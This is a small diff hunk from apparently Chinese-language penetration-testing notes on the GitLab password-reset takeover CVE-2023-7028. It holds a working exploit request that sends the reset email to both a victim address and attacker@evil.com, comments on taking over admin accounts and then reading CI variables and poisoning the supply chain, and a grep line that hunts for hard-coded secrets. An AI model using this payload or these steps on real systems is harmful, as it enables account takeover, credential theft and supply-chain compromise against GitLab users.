@@ -145,7 +145,7 @@ grep -rniE "(api[_-]?key|secret|token|password)\s*[=:]\s*['\"][^'\"]{8,}" .
 # 利用: 目标邮箱 + 攻击者邮箱都收到链接 → 重置目标密码
 POST /users/password HTTP/1.1
 Content-Type: application/x-www-form-urlencoded
-authenticity_token=<token>&user[email][]=<EMAIL-REDACTED>&user[email][]=<EMAIL-REDACTED>
+authenticity_token=<token>&user[email][]=victim@corp.com&user[email][]=attacker@evil.com
 # 2FA 可缓解（重置后仍需 2FA）；自动化工具: CVE-2023-7028.py
 # 获得管理员后: 创建 Runner → 读取全部项目/CI变量/仓库 → 供应链投毒
 
